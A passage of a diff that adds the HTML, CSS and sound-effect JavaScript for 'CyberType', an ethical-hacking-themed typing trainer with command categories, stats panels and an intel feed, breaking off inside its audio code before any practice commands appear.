@@ -1,0 +1,1410 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CyberType — Ethical Hacking Typing Trainer · by Agaba52</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;700&family=Orbitron:wght@400;700;900&family=Space+Mono:wght@400;700&display=swap" rel="stylesheet">
+<style>
+:root {
+  /* Core Kali Palette */
+  --kali-bg: #06060a;
+  --kali-panel: rgba(14, 15, 24, 0.6); 
+  --kali-blue: #2657eb;
+  --kali-cyan: #00d4ff;
+  --kali-green: #39ff14;
+  --kali-red: #ff003c;
+  --kali-purple: #9b30ff;
+  --kali-yellow: #ffd700;
+  
+  /* Upgraded Readability Colors */
+  --kali-white: #ffffff;
+  --kali-text: #e1e7f5; 
+  --kali-muted: #8da0c4; 
+  --kali-pending: #5c6a8a; 
+
+  /* Right panel — refined */
+  --r-bg: #0d1117;
+  --r-surface: rgba(22, 27, 39, 0.85);
+  --r-border: #2a334a;
+  --r-text: #e6edf3;
+  --r-muted: #94a3b8;
+  --r-accent: #00d4ff; 
+
+  --font-mono: 'JetBrains Mono', monospace;
+  --font-ui: 'Orbitron', monospace;
+  --font-r: 'Space Mono', monospace;
+}
+
+*{box-sizing:border-box;margin:0;padding:0}
+
+body {
+  background: var(--kali-bg);
+  color: var(--kali-text);
+  font-family: var(--font-mono);
+  min-height: 100vh;
+  overflow: hidden;
+  display: flex;
+  flex-direction: column;
+}
+
+/* ─── BG CANVAS ─── */
+#bg-canvas { position:fixed; inset:0; z-index:0; pointer-events:none; }
+
+/* ─── MAIN SPLIT LAYOUT ─── */
+#layout {
+  position: relative;
+  z-index: 10;
+  display: flex;
+  flex-direction: row;
+  width: 100%;
+  height: 100vh;
+  overflow: hidden;
+}
+
+/* ══════════════════════════════
+   LEFT PANEL (70%)
+══════════════════════════════ */
+#kali-panel {
+  width: 70%;
+  height: 100vh;
+  display: flex;
+  flex-direction: column;
+  background: transparent;
+  border-right: 1px solid rgba(0, 212, 255, 0.15);
+  overflow: hidden;
+  padding: 0;
+}
+
+/* Welcome overlay */
+#welcome {
+  position: fixed;
+  inset: 0;
+  background: rgba(6, 6, 10, 0.95);
+  backdrop-filter: blur(8px);
+  z-index: 1000;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  flex-direction: column;
+  gap: 18px;
+}
+#welcome.hidden { display: none; }
+.welcome-logo {
+  font-family: var(--font-ui);
+  font-size: 56px;
+  font-weight: 900;
+  color: var(--kali-cyan);
+  letter-spacing: 6px;
+  text-shadow: 0 0 30px rgba(0,212,255,0.6);
+}
+.welcome-logo em { color: var(--kali-white); font-style: normal; }
+.welcome-sub { font-size: 13px; letter-spacing: 4px; text-transform: uppercase; color: var(--kali-muted); font-weight: 500;}
+.welcome-features { display: flex; gap: 18px; margin: 12px 0; flex-wrap: wrap; justify-content: center; }
+.feature-badge {
+  font-size: 11px; letter-spacing: 1px; color: var(--kali-white);
+  border: 1px solid rgba(0,212,255,0.4); padding: 6px 14px; border-radius: 20px;
+  background: rgba(0,212,255,0.05);
+  box-shadow: 0 0 10px rgba(0,212,255,0.1);
+}
+.welcome-start {
+  font-family: var(--font-ui); font-size: 14px; padding: 14px 48px; margin-top: 10px;
+  border: 1px solid var(--kali-cyan); background: rgba(0,212,255,0.1);
+  color: var(--kali-white); cursor: pointer; border-radius: 6px; letter-spacing: 3px;
+  text-transform: uppercase; animation: wPulse 2s ease-in-out infinite; transition: all 0.3s;
+  box-shadow: 0 0 15px rgba(0,212,255,0.3);
+}
+.welcome-start:hover { background: rgba(0,212,255,0.25); transform: translateY(-2px); box-shadow: 0 0 25px rgba(0,212,255,0.6); }
+@keyframes wPulse { 0%,100%{box-shadow:0 0 15px rgba(0,212,255,0.3)} 50%{box-shadow:0 0 30px rgba(0,212,255,0.6)} }
+.welcome-hint { font-size: 12px; color: var(--kali-muted); margin-top: 10px; animation: blink 1.5s infinite; }
+
+/* HEADER */
+.kali-header {
+  display: flex; align-items: center; justify-content: space-between;
+  padding: 12px 20px; background: rgba(6,6,10,0.8); backdrop-filter: blur(10px);
+  border-bottom: 1px solid rgba(0,212,255,0.15);
+  flex-shrink: 0; gap: 15px;
+}
+.logo { font-family: var(--font-ui); font-size: 18px; font-weight: 900; letter-spacing: 3px; color: var(--kali-cyan); text-shadow: 0 0 16px var(--kali-cyan); flex-shrink: 0; }
+.logo span { color: var(--kali-white); }
+.hdr-right { display: flex; gap: 16px; align-items: center; font-size: 11px; color: var(--kali-white); font-family: var(--font-ui); letter-spacing: 1px; flex-shrink: 0; }
+.status-dot { width: 8px; height: 8px; border-radius: 50%; background: var(--kali-cyan); box-shadow: 0 0 10px var(--kali-cyan); animation: sPulse 1.6s ease-in-out infinite; }
+@keyframes sPulse { 0%,100%{opacity:1} 50%{opacity:0.3} }
+
+/* UNIFIED CYAN BUTTON THEME */
+.sound-btn, .cat-btn, .skip-btn-k {
+  background: rgba(0,212,255,0.05); 
+  border: 1px solid rgba(0,212,255,0.3); 
+  color: var(--kali-text);
+  padding: 6px 14px; border-radius: 4px; 
+  font-family: var(--font-ui); font-size: 11px; letter-spacing: 1.5px;
+  cursor: pointer; transition: all 0.2s ease;
+  text-transform: uppercase;
+}
+.sound-btn:hover, .sound-btn.on, .cat-btn:hover, .cat-btn.active, .skip-btn-k:hover { 
+  color: var(--kali-white); 
+  border-color: var(--kali-cyan); 
+  background: rgba(0,212,255,0.2);
+  box-shadow: 0 0 12px rgba(0,212,255,0.4);
+  transform: translateY(-1px);
+}
+.skip-btn-k { margin-left: auto; }
+
+/* STATS BAR */
+.stats-bar {
+  display: flex; gap: 10px; padding: 10px 20px; background: rgba(6,6,10,0.7);
+  border-bottom: 1px solid rgba(0,212,255,0.1); flex-shrink: 0;
+}
+.stat-card {
+  flex: 1; background: var(--kali-panel); border: 1px solid rgba(0,212,255,0.15);
+  padding: 8px 12px; border-radius: 6px; text-align: center;
+  backdrop-filter: blur(4px); box-shadow: 0 4px 10px rgba(0,0,0,0.3);
+}
+.stat-label { font-size: 9px; color: var(--kali-muted); font-family: var(--font-ui); letter-spacing: 2px; text-transform: uppercase; margin-bottom: 4px; font-weight: 700; }
+.stat-val { font-size: 20px; font-weight: 700; color: var(--kali-white); font-family: var(--font-ui); line-height: 1; text-shadow: 0 0 8px rgba(255,255,255,0.2); }
+.stat-card.green .stat-val { color: var(--kali-green); text-shadow: 0 0 10px rgba(57,255,20,0.4);}
+.stat-card.red .stat-val { color: var(--kali-red); text-shadow: 0 0 10px rgba(255,0,60,0.4);}
+.stat-card.gold .stat-val { color: var(--kali-cyan); text-shadow: 0 0 10px rgba(0,212,255,0.4);} 
+.stat-card.purple .stat-val { color: var(--kali-cyan); text-shadow: 0 0 10px rgba(0,212,255,0.4);}
+
+/* CAT ROW */
+.cat-row {
+  display: flex; gap: 8px; padding: 10px 20px; flex-wrap: wrap;
+  background: rgba(6,6,10,0.6); border-bottom: 1px solid rgba(0,212,255,0.1); flex-shrink: 0;
+}
+
+/* PROGRESS */
+.progress-wrap { height: 3px; background: #0b0b14; flex-shrink: 0; }
+.progress-fill { height: 100%; width: 0; background: linear-gradient(90deg,var(--kali-blue),var(--kali-cyan)); box-shadow: 0 0 8px rgba(0,212,255,0.5); transition: width .15s ease-out; }
+
+/* TERMINAL BLOCK */
+.terminal-block {
+  flex: 1; display: flex; flex-direction: column; overflow: hidden;
+  background: linear-gradient(180deg, rgba(12,12,20,0.9), rgba(14,14,24,0.95));
+  border: 1px solid rgba(0,212,255,0.2); margin: 12px 20px 10px;
+  border-radius: 8px; box-shadow: 0 12px 40px rgba(0,0,0,0.7);
+  backdrop-filter: blur(10px);
+}
+.terminal-header {
+  display: flex; align-items: center; gap: 8px; padding: 10px 16px;
+  background: rgba(0,0,0,0.5); border-bottom: 1px solid rgba(0,212,255,0.1); flex-shrink: 0;
+}
+.term-dot { width: 12px; height: 12px; border-radius: 50%; }
+.term-dot.r { background: var(--kali-red); }
+.term-dot.y { background: var(--kali-yellow); }
+.term-dot.g { background: var(--kali-green); }
+.term-title { font-family: var(--font-ui); font-size: 11px; color: var(--kali-text); margin-left: auto; letter-spacing: 2px; font-weight: 700;}
+
+/* MEANING section */
+.meaning-section {
+  padding: 14px 20px 10px; border-bottom: 1px solid rgba(0,212,255,0.1); flex-shrink: 0;
+}
+.meaning-label { font-size: 10px; letter-spacing: 3px; text-transform: uppercase; color: var(--kali-cyan); margin-bottom: 6px; font-family: var(--font-ui); font-weight: 700; }
+.meaning-text { font-size: 14px; color: var(--kali-white); line-height: 1.6; font-weight: 400; text-shadow: 0 0 2px rgba(255,255,255,0.2); }
+
+/* PROMPT + DISPLAY */
+.prompt-line {
+  padding: 12px 20px 6px; gap: 8px; font-size: 14px; color: var(--kali-white);
+  display: flex; align-items: center; flex-shrink: 0;
+}
+.prompt-user { color: var(--kali-green); font-weight: 700; text-shadow: 0 0 5px rgba(57,255,20,0.3);}
+.prompt-host { color: var(--kali-cyan); text-shadow: 0 0 5px rgba(0,212,255,0.3);}
+.prompt-path { color: var(--kali-blue); font-weight: 700;}
+.prompt-hash { color: var(--kali-white); font-weight: 700; }
+
+#cmd-display {
+  padding: 10px 20px 16px; font-size: 22px; font-weight: 500; line-height: 1.7;
+  letter-spacing: 1px; word-break: break-all; cursor: text; min-height: 80px;
+  user-select: none; flex: 1; overflow: hidden;
+}
+
+/* char classes */
+.char.pending   { color: var(--kali-pending); }
+.char.correct   { color: var(--kali-white); text-shadow: 0 0 8px rgba(255,255,255,0.6); }
+.char.wrong     { color: var(--kali-red); background: rgba(255,0,60,0.2); border-radius: 3px; text-shadow: 0 0 8px rgba(255,0,60,0.6); }
+.char.extra     { color: var(--kali-red); text-decoration: underline; text-decoration-color: var(--kali-red); text-decoration-thickness: 2px;}
+.char.cursor::before {
+  content: '';
+  position: absolute; left: -2px; top: 4px; bottom: 4px; width: 3px;
+  background: var(--kali-cyan); border-radius: 2px;
+  animation: blink .8s step-end infinite;
+  box-shadow: 0 0 10px rgba(0,212,255,1);
+}
+.char { position: relative; }
+.cursor-end::after {
+  content: ''; display: inline-block; width: 3px; height: 1em;
+  background: var(--kali-cyan); border-radius: 2px;
+  animation: blink .8s step-end infinite;
+  box-shadow: 0 0 10px rgba(0,212,255,1);
+  vertical-align: text-bottom; margin-left: 4px;
+}
+@keyframes blink { 0%,100%{opacity:1} 50%{opacity:0} }
+
+/* INPUT */
+.input-wrap {
+  display: flex; align-items: center; gap: 10px; padding: 12px 20px;
+  border-top: 1px solid rgba(0,212,255,0.1); flex-shrink: 0; background: rgba(0,0,0,0.3);
+}
+.input-prompt { color: var(--kali-green); font-size: 13px; font-weight: 700; white-space: nowrap; }
+#ghost-input {
+  position: absolute; opacity: 0; pointer-events: none;
+  width: 1px; height: 1px; border: none; outline: none; background: transparent;
+}
+
+/* RESULT FLASH */
+.result-flash {
+  display: none; align-items: center; gap: 10px; padding: 10px 20px;
+  border-top: 1px solid rgba(0,212,255,0.1); font-size: 13px; font-weight: 700; letter-spacing: 1px;
+  animation: slideIn 0.2s ease-out; flex-shrink: 0;
+}
+@keyframes slideIn { from{opacity:0;transform:translateY(-5px)} to{opacity:1;transform:none} }
+.result-flash.correct-flash { display:flex; background:rgba(57,255,20,0.1); color:var(--kali-green); border-top-color:rgba(57,255,20,0.3); text-shadow: 0 0 5px rgba(57,255,20,0.4); }
+.result-flash.wrong-flash   { display:flex; background:rgba(255,0,60,0.1); color:var(--kali-red); border-top-color:rgba(255,0,60,0.3); text-shadow: 0 0 5px rgba(255,0,60,0.4);}
+
+/* FEED */
+.feed {
+  padding: 0 20px 10px; display: flex; flex-direction: column; gap: 6px;
+  max-height: 110px; overflow: hidden; flex-shrink: 0;
+}
+.feed-item {
+  background: var(--kali-panel); border: 1px solid rgba(0,212,255,0.15);
+  padding: 6px 12px; border-radius: 4px; color: var(--kali-text); font-size: 11px;
+  display: flex; gap: 8px; align-items: center; animation: fadeSlide .3s ease;
+  backdrop-filter: blur(4px); box-shadow: 0 2px 8px rgba(0,0,0,0.2);
+}
+.feed-item .tag { color: var(--kali-cyan); font-family: var(--font-ui); font-size: 10px; letter-spacing: 1.5px; font-weight: 700; }
+@keyframes fadeSlide { from{opacity:0;transform:translateY(6px)} to{opacity:1;transform:none} }
+
+/* SHAKE & GLOW */
+@keyframes shake { 0%,100%{transform:translateX(0)} 20%{transform:translateX(-6px)} 40%{transform:translateX(6px)} 60%{transform:translateX(-4px)} 80%{transform:translateX(4px)} }
+.shake { animation: shake 0.35s ease; }
+@keyframes correctGlow { 0%{box-shadow:0 12px 40px rgba(0,0,0,0.7)} 40%{box-shadow:0 0 30px rgba(0,212,255,0.4)} 100%{box-shadow:0 12px 40px rgba(0,0,0,0.7)} }
+.glow-correct { animation: correctGlow 0.6s ease forwards; }
+
+/* ═══════════════════════════════════════════════
+   RIGHT PANEL — INTEL (30%)
+══════════════════════════════ */
+#right-panel {
+  width: 30%;
+  height: 100vh;
+  display: flex;
+  flex-direction: column;
+  background: var(--r-bg);
+  border-left: 1px solid rgba(0,212,255,0.2);
+  overflow: hidden;
+  position: relative;
+  box-shadow: -10px 0 30px rgba(0,0,0,0.5);
+}
+
+/* Canvas for right panel rainbow bubbles */
+#r-bg-canvas { position: absolute; inset: 0; z-index: 0; pointer-events: none; }
+.r-header, .r-score-box, .ticker-area, .ticker-progress, .motivation-space, .r-history { position: relative; z-index: 10; }
+
+.r-header {
+  padding: 16px 20px;
+  border-bottom: 1px solid var(--r-border);
+  background: rgba(10, 13, 20, 0.85);
+  backdrop-filter: blur(8px);
+  flex-shrink: 0;
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+}
+.r-title { font-family: var(--font-r); font-size: 12px; color: var(--kali-white); letter-spacing: 3px; text-transform: uppercase; font-weight: 700; }
+.r-dot { width: 8px; height: 8px; border-radius: 50%; background: var(--r-accent); box-shadow: 0 0 10px var(--r-accent); animation: sPulse 2s ease-in-out infinite; }
+
+.r-score-box {
+  padding: 18px 20px 14px;
+  border-bottom: 1px solid var(--r-border);
+  flex-shrink: 0;
+  background: var(--r-surface);
+  backdrop-filter: blur(8px);
+}
+.r-score-label { font-family: var(--font-r); font-size: 10px; color: var(--r-muted); letter-spacing: 2px; text-transform: uppercase; margin-bottom: 10px; font-weight: 700;}
+.r-score-row { display: flex; gap: 12px; }
+.r-score-item { flex: 1; text-align: center; background: rgba(0,0,0,0.3); padding: 10px 0; border-radius: 6px; border: 1px solid rgba(255,255,255,0.05); }
+.r-score-val { font-family: var(--font-r); font-size: 26px; font-weight: 700; color: var(--kali-white); line-height: 1; margin-bottom: 4px; text-shadow: 0 0 8px rgba(255,255,255,0.3);}
+.r-score-val.good { color: var(--kali-green); text-shadow: 0 0 10px rgba(57,255,20,0.4);}
+.r-score-val.warn { color: var(--kali-yellow); text-shadow: 0 0 10px rgba(255,215,0,0.4);}
+.r-score-val.bad  { color: var(--kali-red); text-shadow: 0 0 10px rgba(255,0,60,0.4);}
+.r-score-lbl { font-size: 9px; color: var(--r-muted); letter-spacing: 1.5px; text-transform: uppercase; font-weight: 700;}
+.r-streak { display: flex; align-items: center; gap: 8px; margin-top: 12px; padding-top: 12px; border-top: 1px solid var(--r-border); }
+.r-streak-label { font-family: var(--font-r); font-size: 11px; color: var(--r-muted); letter-spacing: 1px; text-transform: uppercase;}
+.r-streak-val { font-family: var(--font-r); font-size: 15px; color: var(--kali-cyan); font-weight: 700; text-shadow: 0 0 8px rgba(0,212,255,0.4);}
+.r-streak-fire { font-size: 16px; }
+
+/* TICKER AREA */
+.ticker-area {
+  min-height: 150px;
+  flex-shrink: 0;
+  overflow: hidden;
+  position: relative;
+  padding: 16px 0;
+  border-bottom: 1px solid var(--r-border);
+}
+.ticker-card {
+  position: absolute;
+  left: 20px; right: 20px;
+  background: rgba(18, 23, 34, 0.85);
+  backdrop-filter: blur(10px);
+  border: 1px solid rgba(0,212,255,0.2);
+  border-top: 2px solid var(--kali-cyan); 
+  border-radius: 8px;
+  padding: 20px;
+  box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+  opacity: 0;
+  transform: translateY(20px);
+  transition: opacity 0.5s ease, transform 0.5s ease;
+  pointer-events: none;
+}
+.ticker-card.visible { opacity: 1; transform: translateY(0); }
+.ticker-card.exit { opacity: 0; transform: translateY(-20px); }
+.ticker-type {
+  font-family: var(--font-r); font-size: 9px; letter-spacing: 3px; text-transform: uppercase; margin-bottom: 12px; display: flex; align-items: center; gap: 8px; font-weight: 700;
+}
+.ticker-type.command  { color: var(--kali-green); text-shadow: 0 0 5px rgba(57,255,20,0.5);}
+.ticker-type.tip      { color: var(--kali-purple); text-shadow: 0 0 5px rgba(155,48,255,0.5);}
+.ticker-dot { width: 6px; height: 6px; border-radius: 50%; background: currentColor; flex-shrink: 0; box-shadow: 0 0 8px currentColor;}
+.ticker-cmd {
+  font-family: var(--font-mono); font-size: 13px; color: var(--kali-white);
+  background: rgba(0,212,255,0.1); padding: 8px 12px; border-radius: 4px;
+  border-left: 3px solid var(--kali-cyan); word-break: break-all; line-height: 1.5; margin-bottom: 8px;
+}
+.ticker-meaning { font-size: 12px; color: var(--r-muted); font-family: var(--font-r); line-height: 1.5; }
+
+/* THE NEW MOTIVATION SPACE (Fills the gap gracefully) */
+.motivation-space {
+  flex: 1;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  padding: 20px 30px;
+  position: relative;
+}
+.mot-text {
+  font-family: var(--font-r);
+  font-size: 15px;
+  color: var(--kali-cyan);
+  text-align: center;
+  line-height: 1.6;
+  font-style: italic;
+  opacity: 0;
+  transform: translateY(15px);
+  transition: opacity 1s ease, transform 1s ease;
+  text-shadow: 0 0 10px rgba(0, 212, 255, 0.4);
+}
+.mot-text.visible {
+  opacity: 1;
+  transform: translateY(0);
+}
+
+/* History - Max 3 Items Space Allocation */
+.r-history { border-top: 1px solid var(--r-border); flex-shrink: 0; background: rgba(10, 13, 20, 0.85); backdrop-filter: blur(8px);}
+.r-history-hdr { padding: 10px 20px; background: rgba(0,0,0,0.4); font-family: var(--font-r); font-size: 10px; color: var(--kali-white); letter-spacing: 3px; text-transform: uppercase; border-bottom: 1px solid var(--r-border); font-weight: 700;}
+.r-history-list { padding: 4px 0; display: flex; flex-direction: column; }
+.r-history-item { display: flex; align-items: center; gap: 10px; padding: 12px 20px; border-bottom: 1px solid rgba(33,40,58,0.5); font-size: 12px; animation: fadeIn 0.25s ease; }
+@keyframes fadeIn { from{opacity:0} to{opacity:1} }
+.r-history-item:last-child { border-bottom: none; }
+.h-icon { font-size: 12px; font-weight: bold;}
+.h-cmd  { flex: 1; font-size: 11px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; font-family: var(--font-mono);}
+.h-cat  { font-size: 10px; color: var(--r-muted); flex-shrink: 0; text-transform: uppercase; letter-spacing: 1px; font-family: var(--font-ui);}
+.r-history-item.h-correct .h-icon { color: var(--kali-green); text-shadow: 0 0 5px rgba(57,255,20,0.5);}
+.r-history-item.h-correct .h-cmd  { color: var(--kali-white); }
+.r-history-item.h-wrong .h-icon   { color: var(--kali-red); text-shadow: 0 0 5px rgba(255,0,60,0.5);}
+.r-history-item.h-wrong .h-cmd    { color: var(--r-muted); text-decoration: line-through;}
+.empty-history { padding: 25px 20px; text-align:center; color:var(--r-muted); font-family:var(--font-r); font-size:11px; letter-spacing: 1px;}
+
+/* BURST CANVAS */
+#burst-canvas { position:fixed; inset:0; pointer-events:none; z-index:500; }
+
+/* CREDIT */
+.credit { position:fixed; bottom:8px; right:12px; font-family:var(--font-ui); font-size:10px; color:var(--kali-muted); letter-spacing:3px; z-index:20; text-shadow: 0 0 4px rgba(0,0,0,0.8);}
+
+::-webkit-scrollbar { width: 5px; }
+::-webkit-scrollbar-track { background: rgba(0,0,0,0.2); }
+::-webkit-scrollbar-thumb { background: rgba(0,212,255,0.4); border-radius: 4px; }
+::-webkit-scrollbar-thumb:hover { background: rgba(0,212,255,0.8); }
+
+@media (max-width:768px) {
+  #kali-panel { width: 100%; border-right: none;}
+  #right-panel { display: none; }
+}
+</style>
+</head>
+<body>
+
+<canvas id="bg-canvas"></canvas>
+<canvas id="burst-canvas"></canvas>
+
+<div id="welcome">
+  <div class="welcome-logo">CYBER<em>TYPE</em></div>
+  <div class="welcome-sub">Ethical Hacking · Typing Trainer · by Agaba52</div>
+  <div class="welcome-features">
+    <span class="feature-badge">🔊 Typing Sounds</span>
+    <span class="feature-badge">⚡ 290+ Real Commands</span>
+    <span class="feature-badge">🎯 6 Categories</span>
+    <span class="feature-badge">🔥 Streak Tracking</span>
+    <span class="feature-badge">💡 Motivation Intel</span>
+  </div>
+  <button class="welcome-start" onclick="startApp()">[ INITIALIZE ]</button>
+  <div class="welcome-hint">Press any key to start</div>
+</div>
+
+<div id="layout">
+
+  <div id="kali-panel">
+    <div class="kali-header">
+      <div class="logo">CYBER<span>TYPE</span></div>
+      
+      <div class="hdr-right">
+        <div class="status-dot" id="status-dot"></div>
+        <span id="session-info">ROOT@AGABA52 · SESSION ACTIVE</span>
+        <button class="sound-btn on" id="sound-btn" onclick="toggleSound()">🔊 ON</button>
+      </div>
+    </div>
+
+    <div class="stats-bar">
+      <div class="stat-card green">
+        <div class="stat-label">WPM</div>
+        <div class="stat-val" id="wpm-val">0</div>
+      </div>
+      <div class="stat-card">
+        <div class="stat-label">ACCURACY</div>
+        <div class="stat-val" id="acc-val">—</div>
+      </div>
+      <div class="stat-card red">
+        <div class="stat-label">ERRORS</div>
+        <div class="stat-val" id="err-val">0</div>
+      </div>
+      <div class="stat-card gold">
+        <div class="stat-label">CORRECT</div>
+        <div class="stat-val" id="correct-val">0</div>
+      </div>
+      <div class="stat-card purple">
+        <div class="stat-label">SCORE</div>
+        <div class="stat-val" id="score-val">0</div>
+      </div>
+    </div>
+
+    <div class="cat-row">
+      <button class="cat-btn active" data-cat="all" onclick="setCategory('all',this)">ALL</button>
+      <button class="cat-btn" data-cat="linux" onclick="setCategory('linux',this)">LINUX</button>
+      <button class="cat-btn" data-cat="windows" onclick="setCategory('windows',this)">WINDOWS</button>
+      <button class="cat-btn" data-cat="network" onclick="setCategory('network',this)">NETWORK</button>
+      <button class="cat-btn" data-cat="pentest" onclick="setCategory('pentest',this)">PENTEST</button>
+      <button class="cat-btn" data-cat="forensics" onclick="setCategory('forensics',this)">FORENSICS</button>
+      <button class="skip-btn-k" onclick="skipCommand()">SKIP →</button>
+    </div>
+
+    <div class="progress-wrap"><div class="progress-fill" id="progress-fill"></div></div>
+
+    <div class="terminal-block" id="typing-card">
+      <div class="terminal-header">
+        <div class="term-dot r"></div>
+        <div class="term-dot y"></div>
+        <div class="term-dot g"></div>
+        <div class="term-title">CYBERTYPE TERMINAL · <span id="cmd-number">#001</span> · <span id="cat-badge-title">ALL</span></div>
+      </div>
+
+      <div class="meaning-section">
+        <div class="meaning-label">What this command does</div>
+        <div class="meaning-text" id="meaning-text">Loading...</div>
+      </div>
+
+      <div class="prompt-line">
+        <span class="prompt-user">root</span>
+        <span style="color:var(--kali-white)">@</span>
+        <span class="prompt-host">Agaba52</span>
+        <span style="color:var(--kali-cyan)">:</span>
+        <span class="prompt-path">~/tools</span>
+        <span class="prompt-hash">#</span>
+      </div>
+
+      <div id="cmd-display"></div>
+
+      <input id="ghost-input" type="text" autocomplete="off" autocorrect="off" autocapitalize="off" spellcheck="false" oninput="handleInput()" onkeydown="handleKey(event)" />
+
+      <div class="progress-wrap" style="margin:0"><div class="progress-fill" id="progress-fill2"></div></div>
+
+      <div class="result-flash" id="result-flash"></div>
+
+      <div class="input-wrap">
+        <span class="input-prompt">root@Agaba52:~#</span>
+        <span id="typing-hint-text" style="font-size:12px;color:var(--kali-muted); font-family: var(--font-r);">type command above · ESC/DEL to skip</span>
+      </div>
+    </div>
+
+    <div id="feed" class="feed"></div>
+  </div>
+
+  <div id="right-panel">
+    <canvas id="r-bg-canvas"></canvas>
+
+    <div class="r-header">
+      <div class="r-title">Intel Feed</div>
+      <div class="r-dot"></div>
+    </div>
+
+    <div class="r-score-box">
+      <div class="r-score-label">Session Stats</div>
+      <div class="r-score-row">
+        <div class="r-score-item">
+          <div class="r-score-val good" id="r-wpm">0</div>
+          <div class="r-score-lbl">WPM</div>
+        </div>
+        <div class="r-score-item">
+          <div class="r-score-val" id="r-acc">—</div>
+          <div class="r-score-lbl">ACC</div>
+        </div>
+        <div class="r-score-item">
+          <div class="r-score-val" id="r-score">0</div>
+          <div class="r-score-lbl">SCORE</div>
+        </div>
+      </div>
+      <div class="r-streak">
+        <span class="r-streak-fire">🔥</span>
+        <span class="r-streak-label">Streak:</span>
+        <span class="r-streak-val" id="r-streak">0</span>
+        <span class="r-streak-label" style="margin-left:auto">Attempted:</span>
+        <span class="r-streak-val" id="r-attempted" style="color:var(--kali-cyan)">0</span>
+      </div>
+    </div>
+
+    <div class="ticker-area" id="ticker-area">
+      <div class="ticker-card" id="ticker-card-a"></div>
+      <div class="ticker-card" id="ticker-card-b"></div>
+    </div>
+    
+    <div id="motivation-space" class="motivation-space">
+      <div id="mot-text" class="mot-text"></div>
+    </div>
+
+    <div class="r-history">
+      <div class="r-history-hdr">Recent Commands</div>
+      <div class="r-history-list" id="r-history-list">
+        <div class="empty-history">// no commands yet</div>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+<div class="credit">BY AGABA52 · KAMPALA, UG</div>
+
+<script>
+// ═══════════════════════════════════════════════
+// AUDIO ENGINE
+// ═══════════════════════════════════════════════
+const AudioCtx = window.AudioContext || window.webkitAudioContext;
+let actx = null;
+let soundOn = true;
+
+function getAudioCtx() { if (!actx) actx = new AudioCtx(); return actx; }
+
+function playCorrect() {
+  if (!soundOn) return;
+  const ctx = getAudioCtx(); const t = ctx.currentTime;
+  const buf = ctx.createBuffer(1, ctx.sampleRate * 0.08, ctx.sampleRate);
+  const data = buf.getChannelData(0);
+  for (let i = 0; i < data.length; i++) data[i] = (Math.random()*2-1)*Math.pow(1-i/data.length,3);
+  const src = ctx.createBufferSource(); src.buffer = buf;
+  const hp = ctx.createBiquadFilter(); hp.type='bandpass'; hp.frequency.value=2500; hp.Q.value=0.8;
+  const gain = ctx.createGain(); gain.gain.setValueAtTime(0.3,t); gain.gain.exponentialRampToValueAtTime(0.001,t+0.08);
+  src.connect(hp); hp.connect(gain); gain.connect(ctx.destination); src.start(t);
+  const osc = ctx.createOscillator(); const g2 = ctx.createGain();
+  osc.type='sine'; osc.frequency.setValueAtTime(180,t); osc.frequency.exponentialRampToValueAtTime(60,t+0.05);
+  g2.gain.setValueAtTime(0.15,t); g2.gain.exponentialRampToValueAtTime(0.001,t+0.06);
+  osc.connect(g2); g2.connect(ctx.destination); osc.start(t); osc.stop(t+0.06);
+}
+
+function playSuccess() {
+  if (!soundOn) return;
+  const ctx = getAudioCtx();
+  for (let c=0; c<6; c++) {
+    const t = ctx.currentTime+c*0.12+Math.random()*0.04;
+    const buf = ctx.createBuffer(1,ctx.sampleRate*0.1,ctx.sampleRate);
+    const data = buf.getChannelData(0);
+    for (let i=0;i<data.length;i++) data[i]=(Math.random()*2-1)*Math.pow(1-i/data.length,2);
+    const src = ctx.createBufferSource(); src.buffer=buf;
+    const bp = ctx.createBiquadFilter(); bp.type='bandpass'; bp.frequency.value=1200+Math.random()*400; bp.Q.value=0.6;
+    const gain = ctx.createGain(); const vol=c<3?0.12+c*0.05:0.25-(c-3)*0.06;
+    gain.gain.setValueAtTime(vol,t); gain.gain.exponentialRampToValueAtTime(0.001,t+0.1);
+    src.connect(bp); bp.connect(gain); gain.connect(ctx.destination); src.start(t);
+  }
+  const osc=ctx.createOscillator(); const g=ctx.createGain();
+  osc.type='sine'; osc.frequency.setValueAtTime(600,ctx.currentTime+0.1); osc.frequency.exponentialRampToValueAtTime(1200,ctx.currentTime+0.5);
+  g.gain.setValueAtTime(0.1,ctx.currentTime+0.1); g.gain.exponentialRampToValueAtTime(0.001,ctx.currentTime+0.6);
+  osc.connect(g); g.connect(ctx.destination); osc.start(ctx.currentTime+0.1); osc.stop(ctx.currentTime+0.65);
+}
+
+function playWrong() {
+  if (!soundOn) return;
+  const ctx=getAudioCtx(); const t=ctx.currentTime;
+  const osc=ctx.createOscillator(); const gain=ctx.createGain();
+  osc.type='sine'; osc.frequency.setValueAtTime(480,t); osc.frequency.exponentialRampToValueAtTime(160,t+0.3);
+  gain.gain.setValueAtTime(0.18,t); gain.gain.exponentialRampToValueAtTime(0.001,t+0.35);
+  osc.connect(gain); gain.connect(ctx.destination); osc.start(t); osc.stop(t+0.4);
+  const lfo=ctx.createOscillator(); const lfoG=ctx.createGain();
+  lfo.frequency.value=8; lfoG.gain.value=16; lfo.connect(lfoG); lfoG.connect(osc.frequency);
+  lfo.start(t); lfo.stop(t+0.4);
+}
+
+function playFail() {
+  if (!soundOn) return;
+  const ctx=getAudioCtx(); const t=ctx.currentTime;
+  const osc=ctx.createOscillator(); const gain=ctx.createGain();
+  osc.type='sine'; osc.frequency.setValueAtTime(550,t); osc.frequency.exponentialRampToValueAtTime(110,t+0.6);
+  gain.gain.setValueAtTime(0.2,t); gain.gain.exponentialRampToValueAtTime(0.001,t+0.65);
+  osc.connect(gain); gain.connect(ctx.destination); osc.start(t); osc.stop(t+0.7);
+  const lfo=ctx.createOscillator(); const lfoG=ctx.createGain();
+  lfo.frequency.value=6; lfoG.gain.value=22; lfo.connect(lfoG); lfoG.connect(osc.frequency);
+  lfo.start(t); lfo.stop(t+0.7);
+}
+
+function toggleSound() {
+  soundOn = !soundOn;
+  const btn = document.getElementById('sound-btn');
